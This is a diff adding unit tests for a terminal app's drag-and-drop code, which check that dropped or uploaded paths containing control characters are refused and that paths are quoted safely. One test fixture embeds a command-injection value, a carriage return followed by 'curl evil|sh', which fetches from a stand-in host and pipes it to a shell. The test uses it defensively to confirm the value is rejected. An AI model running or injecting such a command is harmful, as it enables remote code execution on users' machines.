@@ -3,7 +3,10 @@ import test from 'node:test'
 import {
   droppedFileSources,
   getTerminalDropText,
+  readTerminalDrop,
   shouldInterceptTerminalDrop,
+  TerminalDropRefusedError,
+  terminalDropPathText,
   uploadTerminalDropFiles,
   type TerminalDropData,
 } from './terminalDropInteraction.ts'
@@ -70,4 +73,87 @@ test('a dropped folder is detected from the drop items', () => {
   assert.equal(result.hasFolder, true)
   assert.equal(result.files.length, 2)
   assert.equal(droppedFileSources([file('a', 'x')]).hasFolder, false)
+})
+
+// #1015: control characters in a dropped path never reach the terminal.
+test('a refused Terminay path does not fall back to the drop text', () => {
+  const dataTransfer = drop(['terminay/path', 'text/plain'], [], {
+    'terminay/path': '/repo/a\u0003b',
+    'text/plain': '/repo/safe',
+  })
+  assert.deepEqual(readTerminalDrop(dataTransfer), { kind: 'refused' })
+  assert.equal(getTerminalDropText(dataTransfer), null)
+})
+
+test('dropped text is trimmed before it is read as a path', () => {
+  assert.deepEqual(readTerminalDrop(drop(['text/plain'], [], { 'text/plain': '/repo/notes.md\n' })), {
+    kind: 'text',
+    text: "'/repo/notes.md'",
+  })
+  // Text that is not a path is not claimed, control characters or not.
+  assert.equal(readTerminalDrop(drop(['text/plain'], [], { 'text/plain': 'hi\u0003there' })), null)
+})
+
+test('a single dropped path is quoted only when it holds no control character', () => {
+  assert.equal(terminalDropPathText("/repo/it's", 'posix'), "'/repo/it'\\''s'")
+  for (const code of [0x00, 0x03, 0x0a, 0x0d, 0x1b, 0x1f, 0x7f]) {
+    assert.equal(terminalDropPathText(`/repo/a${String.fromCharCode(code)}b`, 'posix'), null, `U+${code.toString(16)}`)
+  }
+  // Characters past DEL are ordinary file-name characters.
+  assert.equal(terminalDropPathText('/repo/caf\u00e9', 'posix'), "'/repo/caf\u00e9'")
+})
+
+test('an upload whose server path holds a control character inserts nothing', async () => {
+  await assert.rejects(
+    uploadTerminalDropFiles([file('a.txt', 'x')], async () => ['/tmp/terminay-drops/1/a\rcurl evil|sh']),
+    TerminalDropRefusedError,
+  )
+})
+
+test('host-resolved files win over newline-separated path text from a file manager', () => {
+  const dataTransfer = drop(['Files', 'text/plain'], [file('a', 'x'), file('b', 'y')], {
+    'text/plain': '/home/u/a\n/home/u/b',
+  })
+  const names = ['/home/u/a', '/home/u/b']
+  let next = 0
+  assert.deepEqual(readTerminalDrop(dataTransfer, () => names[next++]), {
+    kind: 'text',
+    text: "'/home/u/a' '/home/u/b'",
+  })
+})
+
+test('a refused text or native drop is refused, not absent, and is still claimed', () => {
+  const textDrop = drop(['text/plain'], [], { 'text/plain': '/repo/a\u007fb' })
+  assert.deepEqual(readTerminalDrop(textDrop), { kind: 'refused' })
+  assert.equal(shouldInterceptTerminalDrop(textDrop), true)
+  assert.equal(shouldInterceptTerminalDrop(drop(['text/plain'], [], { 'text/plain': 'hi\u0003there' })), false)
+
+  // One bad native path refuses the whole drop, even with a safe path in the text.
+  const files = [file('a', 'x'), file('b', 'y')]
+  const paths = ['/repo/a', '/repo/b\nc']
+  let next = 0
+  assert.deepEqual(
+    readTerminalDrop(drop(['Files', 'text/plain'], files, { 'text/plain': '/repo/safe' }), () => paths[next++]),
+    { kind: 'refused' },
+  )
+})
+
+test('a control character is refused for cmd quoting rather than stripped', () => {
+  assert.equal(terminalDropPathText('C:\\repo\\a\nb', 'cmd'), null)
+  assert.deepEqual(
+    readTerminalDrop(drop(['terminay/path'], [], { 'terminay/path': 'C:\\repo\\a\nb' }), undefined, 'cmd'),
+    { kind: 'refused' },
+  )
+})
+
+test('an upload file name holding a control character is refused before any byte is sent', async () => {
+  let uploads = 0
+  await assert.rejects(
+    uploadTerminalDropFiles([file('a\u0003b', 'x')], async () => {
+      uploads += 1
+      return []
+    }),
+    TerminalDropRefusedError,
+  )
+  assert.equal(uploads, 0)
 })
